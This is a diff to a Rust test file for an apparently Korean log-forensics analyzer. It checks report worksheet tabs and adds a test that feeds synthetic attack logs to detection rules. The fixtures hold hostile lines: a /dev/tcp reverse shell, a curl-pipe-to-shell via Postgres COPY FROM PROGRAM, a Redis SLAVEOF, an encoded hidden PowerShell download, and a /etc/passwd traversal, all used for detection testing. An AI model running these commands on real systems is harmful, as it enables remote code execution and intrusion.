@@ -450,24 +450,30 @@ fn full_onprem_breach_scenario_evtx_exchange_iis_xml_and_excel_report() -> Resul
         "02_킬체인상관분석",
         "03_공격행위상세추적",
         "04_암호탈취심층분석",
-        "05_AD_DC접속패턴",
         "06_포렌식타임라인",
         "07_의심호스트위험도",
         "08_의심계정및IP",
         "09_IIS웹트래픽현황",
-        "10_IIS오류및인증통계",
-        "11_IIS응답시간및유출",
-        "12_HTTPERR커널오류",
         "13_즉시조치계획",
         "14_일자별추이",
-        "15_스캔파일및헤더현황",
-        "16_용어및규칙사전",
+        "긴급차단_병목",
+        "검사_체크리스트",
+        "증거_파일현황",
     ] {
         assert!(
             workbook_xml.contains(expected_tab),
             "missing Korean worksheet tab `{expected_tab}` in xl/workbook.xml"
         );
     }
+    // Empty domain sheets with no input telemetry MUST be omitted (no meaningless blank tabs).
+    assert!(
+        !workbook_xml.contains("12_HTTPERR커널오류"),
+        "empty HTTPERR sheet must not be created when no HTTPERR logs were supplied"
+    );
+    assert!(
+        !workbook_xml.contains("16_용어및규칙사전"),
+        "static filler glossary sheet must not be created"
+    );
     assert!(
         entries.keys().any(|k| k.starts_with("xl/charts/chart")),
         "Excel workbook must include embedded native charts"
@@ -499,10 +505,12 @@ fn full_onprem_breach_scenario_evtx_exchange_iis_xml_and_excel_report() -> Resul
         .get("xl/workbook.xml")
         .ok_or_else(|| String::from("missing masked workbook.xml"))?;
     assert!(masked_wb.contains("01_Findings_Guide"));
+    assert!(masked_wb.contains("Audit_Checklist"));
+    assert!(masked_wb.contains("Evidence_Custody"));
 
     assert!(fs::read_to_string(&md_path).map_err(|e| e.to_string())?.contains("AD-DCSYNC-001"));
     assert!(fs::read_to_string(&csv_path).map_err(|e| e.to_string())?.contains("EXCH-WEBSHELL-004"));
-    assert!(fs::read_to_string(&json_path).map_err(|e| e.to_string())?.contains("fdai.log_win_dfir.v2"));
+    assert!(fs::read_to_string(&json_path).map_err(|e| e.to_string())?.contains("fdai.log_win_dfir.v3"));
 
     let _ = fs::remove_dir_all(&dir);
     Ok(())
@@ -955,4 +963,197 @@ fn httperr_iis_iishc_proxy_korean_csv_and_ad_deep_attribution_end_to_end() -> Re
 
     let _ = fs::remove_dir_all(&dir);
     Ok(())
+}
+
+#[test]
+fn v3_fdai_241_signatures_multi_os_geoip_ioc_zero_crash_and_checklist_end_to_end(
+) -> Result<(), String> {
+    use fdai_log_win::xlsx_report::{render_onprem_xlsx_bytes, XlsxReportOptions};
+    let dir = std::env::temp_dir().join(format!(
+        "fdai-log-win-v3-full-{}",
+        std::process::id()
+    ));
+    let _ = fs::remove_dir_all(&dir);
+    let logs_dir = dir.join("logs");
+    fs::create_dir_all(&logs_dir).map_err(|e| e.to_string())?;
+
+    // 1. Corrupted .zip file MUST be safely skipped without halting analysis (Zero-Crash guarantee)
+    fs::write(logs_dir.join("corrupted_archive.zip"), b"PK\x03\x04BROKEN_ZIP_PAYLOAD")
+        .map_err(|e| e.to_string())?;
+
+    // 2. IIS W3C with double-encoded path traversal (%252e%252e%252f -> FDAI OWASP CRS rule, previously blocked by 20-keyword filter!),
+    //    SharePoint ToolPane.aspx, /.env 200 OK leak, and Impossible Travel across KR (1.208.1.10) -> US (8.8.4.4)
+    let iis_log = concat!(
+        "#Software: Microsoft Internet Information Services 10.0\n",
+        "#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query cs-username c-ip cs(User-Agent) sc-status sc-bytes cs-bytes time-taken\n",
+        "2026-12-15 02:00:00 10.0.0.10 GET /download/%252e%252e%252f%252e%252e%252fetc/passwd - alice 1.208.1.10 Mozilla/5.0 200 4096 120 15\n",
+        "2026-12-15 02:05:00 10.0.0.10 POST /_layouts/15/ToolPane.aspx DisplayMode=Edit alice 8.8.4.4 Mozilla/5.0 200 1024 800 30\n",
+        "2026-12-15 02:06:00 10.0.0.10 GET /.env - - 198.51.100.88 curl/8.0 200 2048 90 8\n",
+    );
+    fs::write(logs_dir.join("u_ex261215.log"), iis_log).map_err(|e| e.to_string())?;
+
+    // 3. Linux auth.log (SSH brute-force + breakthrough) & auditd (hex proctitle reverse shell)
+    let mut auth_lines = String::new();
+    for i in 0..11 {
+        auth_lines.push_str(&format!(
+            "Dec 15 02:10:{i:02} linweb01 sshd[4401]: Failed password for root from 203.0.113.99 port 51200 ssh2\n"
+        ));
+    }
+    auth_lines.push_str(
+        "Dec 15 02:10:20 linweb01 sshd[4402]: Accepted password for root from 203.0.113.99 port 51201 ssh2\n",
+    );
+    auth_lines.push_str(
+        "Dec 15 02:11:00 esxi01 shell.log: esxcli vm process kill --type=force --world-id=12345\n",
+    );
+    fs::write(logs_dir.join("auth.log"), auth_lines).map_err(|e| e.to_string())?;
+
+    // auditd hex proctitle for `bash -i >& /dev/tcp/198.51.100.9/4444`
+    let rev_hex: String = b"bash -i >& /dev/tcp/198.51.100.9/4444"
+        .iter()
+        .map(|b| format!("{b:02x}"))
+        .collect();
+    let auditd_log = format!(
+        "type=PROCTITLE msg=audit(1765764700.123:901): proctitle={rev_hex}\n"
+    );
+    fs::write(logs_dir.join("audit.log"), auditd_log).map_err(|e| e.to_string())?;
+
+    // 4. Database Audit / Error logs (MSSQL xp_cmdshell + Postgres COPY FROM PROGRAM + Redis SLAVEOF)
+    let db_log = concat!(
+        "2026-12-15 02:12:00.00 spid52 Configuration option 'xp_cmdshell' changed from 0 to 1.\n",
+        "2026-12-15 02:12:10 UTC [1024] STATEMENT: COPY t FROM PROGRAM 'curl http://198.51.100.9/p.sh | sh';\n",
+        "2026-12-15 02:12:20 redis-server: SLAVEOF 198.51.100.9 6379\n",
+    );
+    fs::write(logs_dir.join("db_errorlog.log"), db_log).map_err(|e| e.to_string())?;
+
+    // 5. Kubernetes Audit JSON (pods/exec)
+    let k8s_json = r#"{"apiVersion":"audit.k8s.io/v1","kind":"Event","verb":"create","requestURI":"/api/v1/namespaces/prod/pods/web-0/exec","user":{"username":"rogue-sa"},"sourceIPs":["10.20.0.5"],"objectRef":{"namespace":"prod","resource":"pods","name":"web-0"},"responseStatus":{"code":101}}"#;
+    fs::write(logs_dir.join("k8s_audit.jsonl"), format!("{k8s_json}\n"))
+        .map_err(|e| e.to_string())?;
+
+    // 6. Windows Event XML with PowerShell UTF-16LE Base64 encoded payload
+    let ps_cmd_utf16: Vec<u8> = "Invoke-Expression http://198.51.100.9/c2.ps1"
+        .encode_utf16()
+        .flat_map(u16::to_le_bytes)
+        .collect();
+    let ps_b64 = simple_b64_encode(&ps_cmd_utf16);
+    let win_xml = format!(
+        r#"<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><System><Provider Name="Microsoft-Windows-Security-Auditing"/><EventID>4688</EventID><EventRecordID>9001</EventRecordID><TimeCreated SystemTime="2026-12-15T02:13:00.000Z"/><Channel>Security</Channel><Computer>APP09.corp.local</Computer></System><EventData><Data Name="SubjectUserName">CORP\ops</Data><Data Name="NewProcessName">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data><Data Name="CommandLine">powershell.exe -nop -w hidden -enc {ps_b64}</Data></EventData></Event>"#
+    );
+    fs::write(logs_dir.join("ps_b64.xml"), format!("{win_xml}\n")).map_err(|e| e.to_string())?;
+
+    // 7. Offline IoC list
+    let ioc_path = dir.join("ioc.txt");
+    fs::write(&ioc_path, "# Confirmed attacker IP\n198.51.100.88\n").map_err(|e| e.to_string())?;
+
+    // Verify auto-discovery helper ignores non-log binaries/reports and discovers real logs
+    fs::write(logs_dir.join("fdai-log-win.exe"), b"MZ").map_err(|e| e.to_string())?;
+    let discovered = fdai_log_win::reader::discover_logs_in_dir(&logs_dir);
+    assert!(
+        discovered.len() >= 6 && !discovered.iter().any(|p| p.ends_with("fdai-log-win.exe")),
+        "auto-discovery must find real logs while excluding fdai-log-win.exe"
+    );
+    assert_eq!(
+        fdai_log_win::normalize_pasted_path("  \"C:\\Logs\\Incident\"  "),
+        "C:\\Logs\\Incident"
+    );
+
+    let report = run_onprem_analysis(&AnalyzeOptions {
+        inputs: vec![logs_dir.clone()],
+        ioc_file: Some(ioc_path),
+        tz_offset_min: 540,
+        tz_label: String::from("+09:00"),
+        quiet: true,
+        ..AnalyzeOptions::default()
+    })?;
+
+    assert_eq!(report.schema, "fdai.log_win_dfir.v3");
+    assert_eq!(
+        report.skipped_files_count, 1,
+        "corrupted.zip must be safely skipped without halting the run"
+    );
+    assert!(
+        report.file_coverage.iter().all(|f| f.sha256_hex.len() == 64),
+        "SHA-256 Chain-of-Custody must be computed for every scanned file"
+    );
+
+    let rules: Vec<&str> = report
+        .rule_summaries
+        .iter()
+        .map(|r| r.rule_id.as_str())
+        .collect();
+    assert!(
+        rules.iter().any(|r| r.starts_with("OWASP-CRS-")),
+        "double-encoded traversal must trigger real FDAI OWASP-CRS-* signature ID, got: {rules:?}"
+    );
+    for expected in [
+        "WEB-SHAREPOINT-EXPLOIT-003",
+        "WEB-SENSITIVE-200-EXFIL-004",
+        "LIN-SSH-BRUTE-001",
+        "LIN-SSH-BREACH-002",
+        "LIN-REVSHELL-009",
+        "INFRA-VIRT-VM-KILL-001",
+        "DB-MSSQL-XPCMDSHELL-002",
+        "DB-POSTGRES-RCE-004",
+        "DB-REDIS-RCE-007",
+        "K8S-CLUSTER-ABUSE-001",
+        "IOC-OFFLINE-MATCH-001",
+        "WIN-PS-DECODED-001",
+    ] {
+        assert!(rules.contains(&expected), "missing rule `{expected}` in {rules:?}");
+    }
+
+    assert!(
+        report
+            .geo_anomalies
+            .iter()
+            .any(|g| g.anomaly_type == "impossible_travel" && g.actor == "alice"),
+        "expected Impossible Travel geo anomaly for alice (KR -> US)"
+    );
+    assert!(!report.choke_points.is_empty(), "choke points must be ranked");
+    assert!(
+        report.inspection_checklist.len() >= 300,
+        "inspection checklist must list all 241 FDAI signatures + on-prem rules + engines, got {}",
+        report.inspection_checklist.len()
+    );
+
+    let rendered = render_onprem_xlsx_bytes(&report, &XlsxReportOptions::default())?;
+    let entries = extract_zip_entries(&rendered.bytes)?;
+    let wb_xml = entries
+        .get("xl/workbook.xml")
+        .ok_or_else(|| String::from("missing xl/workbook.xml"))?;
+    for tab in [
+        "00_침해분석요약",
+        "긴급차단_병목",
+        "GeoIP_비시그니처이상",
+        "검사_체크리스트",
+        "증거_파일현황",
+    ] {
+        assert!(wb_xml.contains(tab), "missing v3 tab `{tab}` in {wb_xml}");
+    }
+
+    let _ = fs::remove_dir_all(&dir);
+    Ok(())
+}
+
+fn simple_b64_encode(bytes: &[u8]) -> String {
+    const TABLE: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+    let mut out = String::new();
+    for chunk in bytes.chunks(3) {
+        let b0 = chunk[0];
+        let b1 = *chunk.get(1).unwrap_or(&0);
+        let b2 = *chunk.get(2).unwrap_or(&0);
+        out.push(TABLE[(b0 >> 2) as usize] as char);
+        out.push(TABLE[(((b0 & 3) << 4) | (b1 >> 4)) as usize] as char);
+        if chunk.len() > 1 {
+            out.push(TABLE[(((b1 & 0xf) << 2) | (b2 >> 6)) as usize] as char);
+        } else {
+            out.push('=');
+        }
+        if chunk.len() > 2 {
+            out.push(TABLE[(b2 & 0x3f) as usize] as char);
+        } else {
+            out.push('=');
+        }
+    }
+    out
 }
